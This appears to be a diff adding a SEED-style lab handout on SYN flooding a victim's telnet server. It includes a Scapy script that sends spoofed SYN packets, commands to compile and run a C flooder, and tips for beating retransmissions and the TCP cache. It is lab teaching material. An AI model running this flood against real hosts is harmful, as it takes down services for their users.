@@ -1,0 +1,64 @@
+In a SYN flood, the attacker sends many SYN packets to a server's TCP port but never finishes the three-way handshake, either by spoofing the source addresses or by not answering. Each SYN fills a slot in the server's queue of half-open connections: SYN received, SYN-ACK sent, no ACK yet. When the queue is full, the server cannot accept new connections.
+
+The queue's size is a system setting. On the victim:
+
+```
+root@victim:~# sysctl net.ipv4.tcp_max_syn_backlog
+```
+
+`netstat -nat` shows how much of the queue is used. Half-open connections are in state `SYN_RECV`, and completed ones are `ESTABLISHED`.
+
+### Task 1.1: Launching the attack with Python
+
+This program sends spoofed SYN packets with random source addresses, ports and sequence numbers. Fill in the missing values (`*`), save it as `~/lab/synflood.py`, and run it as root against the victim's telnet server:
+
+```python
+#!/usr/bin/env python3
+from scapy.all import IP, TCP, send
+from ipaddress import IPv4Address
+from random import getrandbits
+
+ip = IP(dst="*.*.*.*")
+tcp = TCP(dport=**, flags='S')
+pkt = ip/tcp
+
+while True:
+    pkt[IP].src    = str(IPv4Address(getrandbits(32)))  # source IP
+    pkt[TCP].sport = getrandbits(16)    # source port
+    pkt[TCP].seq   = getrandbits(32)    # sequence number
+    send(pkt, verbose = 0)
+```
+
+Let it run for at least a minute, then try to telnet to the victim from `user1`. Your attack will very likely fail at first. These are the usual reasons, and what to do about them:
+
+- **The TCP cache.** When SYN cookies are off, the kernel reserves a quarter of the queue for "proven destinations": hosts that connected to the victim before the attack can still connect during it. Before you attack, clear the victim's record of them:
+
+  ```
+  root@victim:~# ip tcp_metrics show
+  root@victim:~# ip tcp_metrics flush
+  ```
+
+- **Retransmissions.** The victim resends each SYN-ACK several times (`sysctl net.ipv4.tcp_synack_retries`, 5 by default), then frees the slot. Your program and the real telnet SYN race for each freed slot, and Python may be too slow to win. Run several copies of your program at once. How many do you need for a reasonable success rate?
+
+- **The queue's size.** A smaller queue is easier to fill. On the victim, try `sysctl -w net.ipv4.tcp_max_syn_backlog=80`; a quarter is reserved, so about 60 slots are left. While the attack runs, count the half-open connections:
+
+  ```
+  root@victim:~# netstat -tna | grep SYN_RECV | wc -l
+  root@victim:~# ss -n state syn-recv sport = :23 | wc -l
+  ```
+
+### Task 1.2: Launching the attack with C
+
+If you can send spoofed SYN packets fast enough, every problem above goes away except the TCP cache. `~/lab/volumes/synflood.c` is SEED's C version. Restore the queue's size to its first value, then compile the program and attack the victim with it:
+
+```
+$ cd ~/lab/volumes
+$ gcc -o synflood synflood.c
+$ sudo ./synflood 10.9.0.5 23
+```
+
+Compare the result with the Python version's, and explain the difference.
+
+**Check:** passes while the victim's telnet queue is full of half-open connections (at least 20), so press it while your attack is running.
+
+> **Differs from SEED:** SEED's Task 1.3 (SYN cookies) is left out, because this kernel is built without them. Under emulation, Python sends packets more slowly than on SEED's virtual machine, so you may need more copies of your Python program.
